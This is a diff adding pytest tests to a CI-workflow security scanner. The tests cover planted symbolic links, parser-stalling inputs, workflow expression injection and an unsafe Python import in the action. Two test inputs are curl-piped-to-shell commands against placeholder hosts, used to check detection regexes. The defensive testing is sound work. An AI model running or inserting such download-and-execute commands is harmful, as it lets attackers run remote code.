@@ -15,6 +15,7 @@ from __future__ import annotations
 
 import json
 import os
+import re
 import socket
 import subprocess
 import sys
@@ -286,3 +287,91 @@ def test_escaping_config_makes_the_cli_exit_2(tmp_path: Path, capsys):
     assert main(["scan", str(repo)]) == 2
     assert "inside" in capsys.readouterr().err
     assert not (tmp_path / "pwned-dir").exists()
+
+
+# --- what a hostile project tries against pipeward itself ---------------------
+
+
+def _repo(tmp_path: Path) -> Path:
+    repo = tmp_path / "repo"
+    (repo / ".github" / "workflows").mkdir(parents=True)
+    (repo / ".github" / "workflows" / "ci.yml").write_text("on: push\njobs: {}\n", encoding="utf-8")
+    return repo
+
+
+def _link(link: Path, target: Path, folder: bool = False) -> None:
+    try:
+        link.symlink_to(target, target_is_directory=folder)
+    except OSError:
+        pytest.skip("this system does not allow symbolic links here")
+
+
+def test_a_planted_link_does_not_make_the_report_overwrite_a_file(tmp_path: Path, monkeypatch):
+    from pipeward.cli import main
+
+    repo, mine = _repo(tmp_path), tmp_path / "mine.txt"
+    mine.write_text("mine", encoding="utf-8")
+    (repo / "out").mkdir()
+    _link(repo / "out" / "report.html", mine)
+    _link(repo / "baseline.json", mine)
+    monkeypatch.chdir(repo)
+    assert main(["scan", ".", "--format", "html", "--out", "out"]) == 2
+    assert main(["scan", ".", "--format", "none", "--write-baseline", "baseline.json"]) == 2
+    assert mine.read_text(encoding="utf-8") == "mine"
+
+
+def test_a_planted_output_folder_is_refused(tmp_path: Path, monkeypatch):
+    from pipeward.cli import main
+
+    repo, outside = _repo(tmp_path), tmp_path / "outside"
+    outside.mkdir()
+    _link(repo / "out", outside, folder=True)
+    monkeypatch.chdir(repo)
+    assert main(["scan", ".", "--format", "html", "--out", "out"]) == 2
+    assert not list(outside.iterdir())
+
+
+@pytest.mark.parametrize("fragment", ["${{ ", "curl ", "curl x | ", "wget -q "])
+def test_repeated_fragments_take_linear_time(tmp_path: Path, fragment: str):
+    repo = _repo(tmp_path)
+    body = json.dumps(fragment * (150_000 // len(fragment)))
+    (repo / ".github" / "workflows" / "ci.yml").write_text(
+        f"on: push\njobs: {{a: {{runs-on: x, steps: [{{run: {body}}}]}}}}\n", encoding="utf-8"
+    )
+    began = time.perf_counter()
+    scan(repo, ScanConfig())
+    assert time.perf_counter() - began < 15
+
+
+def test_an_expression_after_an_unclosed_one_is_still_read(tmp_path: Path):
+    repo = _repo(tmp_path)
+    (repo / ".github" / "workflows" / "ci.yml").write_text(
+        "on: pull_request_target\njobs:\n  a:\n    runs-on: x\n    steps:\n"
+        "      - run: echo ${{ x ${{ github.event.pull_request.title }}\n",
+        encoding="utf-8",
+    )
+    assert "expression-injection" in {f.kind for f in scan(repo, ScanConfig()).findings}
+
+
+@pytest.mark.parametrize(
+    "line",
+    ["curl a curl https://x.example/i.sh | sh", "curl https://curl.example/wget | sudo bash"],
+)
+def test_download_piped_to_a_shell_is_found_with_several_downloads(line: str):
+    from pipeward.rules.integrity import DOWNLOAD_RE, PIPE_TO_SHELL_RE
+
+    assert PIPE_TO_SHELL_RE.search(line)
+    assert DOWNLOAD_RE.search(line)
+
+
+def test_the_action_does_not_import_python_from_the_project():
+    """`python -m x` and `python -` look for modules in the current folder: the checkout."""
+    text = (Path(__file__).parents[1] / "action.yml").read_text(encoding="utf-8")
+    calls = [ln.strip() for ln in text.splitlines() if re.match(r"\s*python3?\s", ln)]
+    assert calls and all(" -I " in c for c in calls), calls
+
+
+def test_the_ai_key_does_not_follow_a_redirect():
+    from pipeward.ai import _NoRedirect
+
+    assert _NoRedirect().redirect_request(None, None, 302, "", {}, "https://other.example") is None
